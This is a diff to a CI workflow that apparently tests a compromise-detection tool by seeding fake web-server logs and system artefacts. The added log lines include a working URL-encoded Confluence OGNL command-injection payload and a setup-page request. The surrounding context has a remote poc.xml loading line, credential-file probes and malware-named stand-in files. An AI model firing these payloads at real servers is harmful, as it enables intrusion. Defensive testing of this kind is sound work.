@@ -23,6 +23,8 @@ jobs:
         A firewall rule is named "Microsoft Sync"
         were run here. The AI agent that named itself ARTEX
         from the user agent Spider-UA
+        CVE-2022-26134 (Confluence OGNL
+        CVE-2023-22515 (Confluence setup page
     steps:
       - uses: actions/checkout@v4
       - name: Lists
@@ -73,7 +75,10 @@ jobs:
             "2026-12-09 05:11:38 10.0.0.1 GET /.git/artex_probe_9f3a1c - 443 - 192.0.2.31 Mozilla/5.0+(compatible;+ARTEX-recon/1.0) - 404 0 0 5",
             "2026-12-11 02:14:00 10.0.0.1 GET /gcpkey.json - 443 - 198.51.100.41 Mozilla/5.0 - 200 0 0 5",
             "2026-12-11 02:14:02 10.0.0.1 GET /gcpkey.json - 443 - 198.51.100.42 Mozilla/5.0 - 200 0 0 5",
-            "2026-12-12 10:00:00 10.0.0.1 GET / - 443 - 198.51.100.50 Spider-UA - 200 0 0 5") | Add-Content C:\inetpub\logs\LogFiles\W3SVC1\u_ex261201.log
+            "2026-12-12 10:00:00 10.0.0.1 GET / - 443 - 198.51.100.50 Spider-UA - 200 0 0 5",
+            # 1.4.1: the two Confluence requests our decoys recorded on 12 December
+            "2026-12-12 18:02:10 10.0.0.1 GET /%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.getInputStream%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%27id%27%29%29%29%29%7D/ - 443 - 192.0.2.60 Mozilla/5.0 - 404 0 0 5",
+            "2026-12-12 18:02:11 10.0.0.1 GET /setup/setupadministrator.action - 443 - 192.0.2.60 Mozilla/5.0 - 200 0 0 5") | Add-Content C:\inetpub\logs\LogFiles\W3SVC1\u_ex261201.log
           New-NetFirewallRule -DisplayName "Microsoft Sync" -Direction Inbound -Action Allow -Protocol TCP -LocalPort 60105 -Program "C:\Users\Public\stand-in.exe" | Out-Null
           $h = Join-Path $env:APPDATA "Microsoft\Windows\PowerShell\PSReadLine"
           New-Item -ItemType Directory -Force $h | Out-Null
@@ -160,6 +165,8 @@ jobs:
         /tmp/.fsb exists
         from the user agent Spider-UA
         is a program under a hidden name .s<number>
+        CVE-2022-26134 (Confluence OGNL
+        CVE-2023-22515 (Confluence setup page
       # Linux only: /bin, /usr/bin, /lib and /dev cannot take files on macOS, and macOS has no /proc to read processes from.
       NEW_CHECKS_LINUX: |
         P2PInfect's firewall script renames wget to wgbtx
@@ -221,7 +228,9 @@ jobs:
             '198.51.100.41 - - [11/Dec/2026:02:14:00 +0000] "GET /gcpkey.json HTTP/1.1" 200 300 "-" "Mozilla/5.0"' \
             '198.51.100.42 - - [11/Dec/2026:02:14:02 +0000] "GET /gcpkey.json HTTP/1.1" 200 300 "-" "python-requests/2.32.5"' \
             '192.0.2.33 - - [06/Dec/2026:10:00:00 +0000] "GET /wp-content/x.php?k=0123456789abcdef HTTP/1.1" 200 10 "-" "x"' \
-            '198.51.100.50 - - [12/Dec/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 10 "-" "Spider-UA"' | sudo tee -a /var/log/nginx/access.log >/dev/null
+            '198.51.100.50 - - [12/Dec/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 10 "-" "Spider-UA"' \
+            '192.0.2.60 - - [12/Dec/2026:18:02:10 +0000] "GET /%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.getInputStream%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%27id%27%29%29%29%29%7D/ HTTP/1.1" 404 10 "-" "Mozilla/5.0"' \
+            '192.0.2.60 - - [12/Dec/2026:18:02:11 +0000] "GET /setup/setupadministrator.action HTTP/1.1" 200 10 "-" "Mozilla/5.0"' | sudo tee -a /var/log/nginx/access.log >/dev/null
           echo '2026-12-03 04:08:38 WARN | ClassPathXmlApplicationContext http://198.51.100.7:48180/poc.xml' | sudo tee -a /var/log/activemq/activemq.log >/dev/null
           if [ "$(uname)" = Linux ]; then
             printf 'stand-in\n' | sudo tee /bin/systemd-worker /usr/bin/wgbtx /lib/libs.so.1 >/dev/null
